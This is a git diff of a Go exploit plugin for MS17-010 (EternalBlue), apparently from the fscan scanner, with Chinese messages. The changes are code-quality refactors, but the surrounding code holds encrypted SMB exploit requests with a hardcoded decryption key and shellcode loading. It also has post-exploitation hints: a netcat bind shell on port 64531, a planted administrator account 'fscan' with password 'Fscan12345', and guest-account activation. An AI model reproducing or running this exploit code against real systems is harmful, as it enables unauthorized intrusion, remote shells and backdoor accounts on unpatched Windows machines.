@@ -8,7 +8,7 @@ import (
 	"encoding/binary"
 	"encoding/hex"
 	"fmt"
-	"io/ioutil"
+	"os"
 	"strings"
 	"time"
 
@@ -111,7 +111,7 @@ func (p *MS17010Plugin) Exploit(ctx context.Context, info *common.HostInfo, cred
 		}
 	}
 
-	output.WriteString(fmt.Sprintf("\n[漏洞确认] ✅ MS17-010漏洞存在\n"))
+	output.WriteString("\n[漏洞确认] ✅ MS17-010漏洞存在\n")
 	if osVersion != "" {
 		output.WriteString(fmt.Sprintf("[操作系统] %s\n", osVersion))
 	}
@@ -148,7 +148,7 @@ func (p *MS17010Plugin) Exploit(ctx context.Context, info *common.HostInfo, cred
 				output.WriteString(fmt.Sprintf("  nc %s 64531\n", info.Host))
 			case "add":
 				output.WriteString("\n[访问建议] 已添加管理员账户，可以通过以下方式连接:\n")
-				output.WriteString(fmt.Sprintf("  用户名: fscan  密码: Fscan12345\n"))
+				output.WriteString("  用户名: fscan  密码: Fscan12345\n")
 				output.WriteString(fmt.Sprintf("  RDP: mstsc /v:%s\n", info.Host))
 			case "guest":
 				output.WriteString("\n[访问建议] 已激活Guest账户，可以直接远程连接\n")
@@ -213,18 +213,16 @@ var defaultKey = "0123456789abcdef"
 
 // SMB协议加密的请求数据 (从原始MS17010.go复制)
 var (
-	negotiateProtocolRequestEnc  = "G8o+kd/4y8chPCaObKK8L9+tJVFBb7ntWH/EXJ74635V3UTXA4TFOc6uabZfuLr0Xisnk7OsKJZ2Xdd3l8HNLdMOYZXAX5ZXnMC4qI+1d/MXA2TmidXeqGt8d9UEF5VesQlhP051GGBSldkJkVrP/fzn4gvLXcwgAYee3Zi2opAvuM6ScXrMkcbx200ThnOOEx98/7ArteornbRiXQjnr6dkJEUDTS43AW6Jl3OK2876Yaz5iYBx+DW5WjiLcMR+b58NJRxm4FlVpusZjBpzEs4XOEqglk6QIWfWbFZYgdNLy3WaFkkgDjmB1+6LhpYSOaTsh4EM0rwZq2Z4Lr8TE5WcPkb/JNsWNbibKlwtNtp94fIYvAWgxt5mn/oXpfUD"
-	sessionSetupRequestEnc       = "52HeCQEbsSwiSXg98sdD64qyRou0jARlvfQi1ekDHS77Nk/8dYftNXlFahLEYWIxYYJ8u53db9OaDfAvOEkuox+p+Ic1VL70r9Q5HuL+NMyeyeN5T5el07X5cT66oBDJnScs1XdvM6CBRtj1kUs2h40Z5Vj9EGzGk99SFXjSqbtGfKFBp0DhL5wPQKsoiXYLKKh9NQiOhOMWHYy/C+Iwhf3Qr8d1Wbs2vgEzaWZqIJ3BM3z+dhRBszQoQftszC16TUhGQc48XPFHN74VRxXgVe6xNQwqrWEpA4hcQeF1+QqRVHxuN+PFR7qwEcU1JbnTNISaSrqEe8GtRo1r2rs7+lOFmbe4qqyUMgHhZ6Pwu1bkhrocMUUzWQBogAvXwFb8"
-	treeConnectRequestEnc        = "+b/lRcmLzH0c0BYhiTaYNvTVdYz1OdYYDKhzGn/3T3P4b6pAR8D+xPdlb7O4D4A9KMyeIBphDPmEtFy44rtto2dadFoit350nghebxbYA0pTCWIBd1kN0BGMEidRDBwLOpZE6Qpph/DlziDjjfXUz955dr0cigc9ETHD/+f3fELKsopTPkbCsudgCs48mlbXcL13GVG5cGwKzRuP4ezcdKbYzq1DX2I7RNeBtw/vAlYh6etKLv7s+YyZ/r8m0fBY9A57j+XrsmZAyTWbhPJkCg=="
-	transNamedPipeRequestEnc     = "k/RGiUQ/tw1yiqioUIqirzGC1SxTAmQmtnfKd1qiLish7FQYxvE+h4/p7RKgWemIWRXDf2XSJ3K0LUIX0vv1gx2eb4NatU7Qosnrhebz3gUo7u25P5BZH1QKdagzPqtitVjASpxIjB3uNWtYMrXGkkuAm8QEitberc+mP0vnzZ8Nv/xiiGBko8O4P/wCKaN2KZVDLbv2jrN8V/1zY6fvWA=="
-	trans2SessionSetupRequestEnc = "JqNw6PUKcWOYFisUoUCyD24wnML2Yd8kumx9hJnFWbhM2TQkRvKHsOMWzPVfggRrLl8sLQFqzk8bv8Rpox3uS61l480Mv7HdBPeBeBeFudZMntXBUa4pWUH8D9EXCjoUqgAdvw6kGbPOOKUq3WmNb0GDCZapqQwyUKKMHmNIUMVMAOyVfKeEMJA6LViGwyvHVMNZ1XWLr0xafKfEuz4qoHiDyVWomGjJt8DQd6+jgLk="
+	negotiateProtocolRequestEnc = "G8o+kd/4y8chPCaObKK8L9+tJVFBb7ntWH/EXJ74635V3UTXA4TFOc6uabZfuLr0Xisnk7OsKJZ2Xdd3l8HNLdMOYZXAX5ZXnMC4qI+1d/MXA2TmidXeqGt8d9UEF5VesQlhP051GGBSldkJkVrP/fzn4gvLXcwgAYee3Zi2opAvuM6ScXrMkcbx200ThnOOEx98/7ArteornbRiXQjnr6dkJEUDTS43AW6Jl3OK2876Yaz5iYBx+DW5WjiLcMR+b58NJRxm4FlVpusZjBpzEs4XOEqglk6QIWfWbFZYgdNLy3WaFkkgDjmB1+6LhpYSOaTsh4EM0rwZq2Z4Lr8TE5WcPkb/JNsWNbibKlwtNtp94fIYvAWgxt5mn/oXpfUD"
+	sessionSetupRequestEnc      = "52HeCQEbsSwiSXg98sdD64qyRou0jARlvfQi1ekDHS77Nk/8dYftNXlFahLEYWIxYYJ8u53db9OaDfAvOEkuox+p+Ic1VL70r9Q5HuL+NMyeyeN5T5el07X5cT66oBDJnScs1XdvM6CBRtj1kUs2h40Z5Vj9EGzGk99SFXjSqbtGfKFBp0DhL5wPQKsoiXYLKKh9NQiOhOMWHYy/C+Iwhf3Qr8d1Wbs2vgEzaWZqIJ3BM3z+dhRBszQoQftszC16TUhGQc48XPFHN74VRxXgVe6xNQwqrWEpA4hcQeF1+QqRVHxuN+PFR7qwEcU1JbnTNISaSrqEe8GtRo1r2rs7+lOFmbe4qqyUMgHhZ6Pwu1bkhrocMUUzWQBogAvXwFb8"
+	treeConnectRequestEnc       = "+b/lRcmLzH0c0BYhiTaYNvTVdYz1OdYYDKhzGn/3T3P4b6pAR8D+xPdlb7O4D4A9KMyeIBphDPmEtFy44rtto2dadFoit350nghebxbYA0pTCWIBd1kN0BGMEidRDBwLOpZE6Qpph/DlziDjjfXUz955dr0cigc9ETHD/+f3fELKsopTPkbCsudgCs48mlbXcL13GVG5cGwKzRuP4ezcdKbYzq1DX2I7RNeBtw/vAlYh6etKLv7s+YyZ/r8m0fBY9A57j+XrsmZAyTWbhPJkCg=="
+	transNamedPipeRequestEnc    = "k/RGiUQ/tw1yiqioUIqirzGC1SxTAmQmtnfKd1qiLish7FQYxvE+h4/p7RKgWemIWRXDf2XSJ3K0LUIX0vv1gx2eb4NatU7Qosnrhebz3gUo7u25P5BZH1QKdagzPqtitVjASpxIjB3uNWtYMrXGkkuAm8QEitberc+mP0vnzZ8Nv/xiiGBko8O4P/wCKaN2KZVDLbv2jrN8V/1zY6fvWA=="
 
 	// SMB协议解密后的请求数据
-	negotiateProtocolRequest  []byte
-	sessionSetupRequest       []byte
-	treeConnectRequest        []byte
-	transNamedPipeRequest     []byte
-	trans2SessionSetupRequest []byte
+	negotiateProtocolRequest []byte
+	sessionSetupRequest      []byte
+	treeConnectRequest       []byte
+	transNamedPipeRequest    []byte
 )
 
 // 初始化解密SMB协议数据
@@ -278,18 +276,6 @@ func init() {
 		common.LogError(fmt.Sprintf("管道请求解码错误: %v", err))
 		return
 	}
-
-	// 解密会话设置请求
-	decrypted, err = aesDecrypt(trans2SessionSetupRequestEnc, defaultKey)
-	if err != nil {
-		common.LogError(fmt.Sprintf("会话设置解密错误: %v", err))
-		return
-	}
-	trans2SessionSetupRequest, err = hex.DecodeString(decrypted)
-	if err != nil {
-		common.LogError(fmt.Sprintf("会话设置解码错误: %v", err))
-		return
-	}
 }
 
 // checkMS17010Vulnerability 检测MS17-010漏洞 (从原始MS17010.go复制和适配)
@@ -311,9 +297,10 @@ func (p *MS17010Plugin) checkMS17010Vulnerability(ip string) (bool, string, erro
 	}
 
 	reply := make([]byte, 1024)
-	if n, err := conn.Read(reply); err != nil || n < 36 {
-		if err != nil {
-			return false, "", fmt.Errorf("读取协议响应错误: %w", err)
+	n, readErr := conn.Read(reply)
+	if readErr != nil || n < 36 {
+		if readErr != nil {
+			return false, "", fmt.Errorf("读取协议响应错误: %w", readErr)
 		}
 		return false, "", fmt.Errorf("协议响应不完整")
 	}
@@ -327,10 +314,10 @@ func (p *MS17010Plugin) checkMS17010Vulnerability(ip string) (bool, string, erro
 		return false, "", fmt.Errorf("发送会话请求错误: %w", err)
 	}
 
-	n, err := conn.Read(reply)
-	if err != nil || n < 36 {
-		if err != nil {
-			return false, "", fmt.Errorf("读取会话响应错误: %w", err)
+	n, readErr = conn.Read(reply)
+	if readErr != nil || n < 36 {
+		if readErr != nil {
+			return false, "", fmt.Errorf("读取会话响应错误: %w", readErr)
 		}
 		return false, "", fmt.Errorf("会话响应不完整")
 	}
@@ -364,9 +351,10 @@ func (p *MS17010Plugin) checkMS17010Vulnerability(ip string) (bool, string, erro
 		return false, osVersion, fmt.Errorf("发送树连接请求错误: %w", err)
 	}
 
-	if n, err := conn.Read(reply); err != nil || n < 36 {
-		if err != nil {
-			return false, osVersion, fmt.Errorf("读取树连接响应错误: %w", err)
+	n, readErr = conn.Read(reply)
+	if readErr != nil || n < 36 {
+		if readErr != nil {
+			return false, osVersion, fmt.Errorf("读取树连接响应错误: %w", readErr)
 		}
 		return false, osVersion, fmt.Errorf("树连接响应不完整")
 	}
@@ -382,9 +370,10 @@ func (p *MS17010Plugin) checkMS17010Vulnerability(ip string) (bool, string, erro
 		return false, osVersion, fmt.Errorf("发送管道请求错误: %w", err)
 	}
 
-	if n, err := conn.Read(reply); err != nil || n < 36 {
-		if err != nil {
-			return false, osVersion, fmt.Errorf("读取管道响应错误: %w", err)
+	n, readErr = conn.Read(reply)
+	if readErr != nil || n < 36 {
+		if readErr != nil {
+			return false, osVersion, fmt.Errorf("读取管道响应错误: %w", readErr)
 		}
 		return false, osVersion, fmt.Errorf("管道响应不完整")
 	}
@@ -454,7 +443,7 @@ func (p *MS17010Plugin) executeMS17010Exploit(info *common.HostInfo) error {
 	default:
 		// 从文件读取或直接使用提供的shellcode
 		if strings.Contains(common.Shellcode, "file:") {
-			read, err := ioutil.ReadFile(common.Shellcode[5:])
+			read, err := os.ReadFile(common.Shellcode[5:])
 			if err != nil {
 				return fmt.Errorf("读取Shellcode文件失败: %w", err)
 			}
